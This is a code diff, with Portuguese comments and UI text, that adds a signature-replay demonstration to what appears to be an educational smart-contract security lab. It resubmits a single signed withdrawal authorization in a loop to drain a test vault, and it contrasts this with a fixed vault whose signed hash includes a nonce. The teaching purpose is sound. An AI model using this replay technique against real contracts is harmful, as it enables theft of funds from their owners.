@@ -300,6 +300,7 @@ async function simulateAndSend(to, data, log, gas = '0x30d40') {
 const lab = {}; // estado por ataque (so memoria da aba)
 const BATCH_ABI = ['function batchTransfer(address[] receivers, uint256 value)', 'function balanceOf(address) view returns (uint256)'];
 const HALF = 2n ** 255n;
+const REPLAY_ABI = ['function withdraw(address to, uint256 amount, bytes sig)', 'function nonce() view returns (uint256)'];
 const PROXY_ABI = ['function initialize(address)', 'function sweep(address)', 'function owner() view returns (address)'];
 const ATTACKS = {
   overflow: {
@@ -367,6 +368,42 @@ const ATTACKS = {
       const { data } = await api('/api/lab/proxy/attack', { proxy: lab.proxy.addr });
       for (const step of ['initialize', 'sweep']) log(`${step}(): ${data[step].ok ? 'PASSOU' : 'REVERTEU'}${data[step].reason ? ` (simulação: ${data[step].reason})` : ''}`, data[step].ok ? 'err' : 'ok');
       log(data.sweep.ok ? 'Explorado: o atacante virou dono do proxy e levou o ETH.' : 'Bloqueado: initialize() não roda de novo e sweep() exige o dono.', data.sweep.ok ? 'err' : 'ok');
+    } }],
+  },
+  replay: {
+    title: '🔁 Replay de assinatura (saque autorizado por assinatura)',
+    text: 'O cofre paga quem apresentar uma assinatura do signer sobre (destinatário, valor). No cofre vulnerável o hash assinado não tem nonce, chainId nem endereço do cofre: a mesma assinatura vale para sempre e pode ser reenviada quantas vezes quiser até esvaziar o cofre. No corrigido o hash inclui o nonce do cofre, que sobe a cada saque, então a assinatura só vale uma vez.',
+    async rows() {
+      const r = lab.replay?.mode === cfg.mode ? lab.replay : null;
+      if (!r) return [['cofre', '—', 'clique em "Criar cofre e pedir autorização"']];
+      const [vb, mb] = await Promise.all([rpc('eth_getBalance', [r.vault, 'latest']), rpc('eth_getBalance', [wallet.address, 'latest'])]);
+      const rows = [['cofre', short(r.vault), `${fmtEth(vb)} ETH`], ['eu', short(wallet.address), `${fmtEth(mb)} ETH`], ['saques com a mesma assinatura', short(r.sig.slice(0, 42)), `${r.used} aceito(s) de ${r.tries} tentativa(s)`]];
+      if (r.mode === 'fixed') rows.push(['nonce do cofre', short(r.vault), (await readUint(r.vault, REPLAY_ABI, 'nonce')).toString()]);
+      return rows;
+    },
+    async useSig(log) { // reenvia a MESMA assinatura; devolve true se o cofre pagou
+      const r = lab.replay; if (r?.mode !== cfg.mode) throw new Error('crie o cofre e peça a autorização antes (no modo atual)');
+      r.tries++;
+      const rec = await simulateAndSend(r.vault, callData(REPLAY_ABI, 'withdraw', [wallet.address, r.amountWei, r.sig]), log, '0x30d40');
+      const ok = rec.status === '0x1'; if (ok) r.used++;
+      const msg = ok ? (r.tries === 1 ? `Saque #1 PAGO (0,5 ETH): uso legítimo da autorização.` : `Saque #${r.tries} PAGO (0,5 ETH) com a MESMA assinatura: replay aceito.`)
+        : cfg.mode === 'fixed' ? `Saque #${r.tries} RECUSADO: a assinatura já foi consumida (o nonce do cofre mudou, o hash assinado não bate mais).`
+        : `Saque #${r.tries} RECUSADO: o cofre ficou sem saldo. A assinatura continuaria válida para sempre.`;
+      log(msg, ok && r.tries > 1 ? 'err' : 'ok');
+      return ok;
+    },
+    steps: [{ label: 'Criar cofre (5 ETH) e pedir 1 autorização assinada de 0,5 ETH', async run(log) {
+      log('O servidor cria um cofre novo (5 ETH) e a conta #6 (signer) assina UMA autorização: "pagar 0,5 ETH a mim".');
+      const { data: v } = await api('/api/lab/replay/new', {});
+      if (!v.vault) throw new Error(v.error ?? 'não foi possível criar o cofre (reinicie a loja?)');
+      const { data: a } = await api('/api/lab/replay/sign', { vault: v.vault, to: wallet.address });
+      if (!a.sig) throw new Error(a.error ?? 'sem assinatura');
+      lab.replay = { vault: v.vault, mode: cfg.mode, sig: a.sig, amountWei: a.amountWei, used: 0, tries: 0 };
+      log(`Cofre ${v.vault}. Assinatura: ${a.sig.slice(0, 22)}…`, 'ok');
+      log(cfg.mode === 'vulnerable' ? 'Hash assinado = keccak256(destinatário, valor): sem nonce, sem chainId, sem endereço do cofre.' : `Hash assinado = keccak256(chainId, cofre, destinatário, valor, nonce=${a.nonce}).`);
+    } }, { label: 'Usar a assinatura (clique várias vezes)', async run(log) { await this.useSig(log); } },
+    { label: 'Replay: repetir a mesma assinatura até esvaziar (máx. 12)', async run(log) {
+      for (let i = 0; i < 12; i++) { if (!(await this.useSig(log))) break; }
     } }],
   },
 };
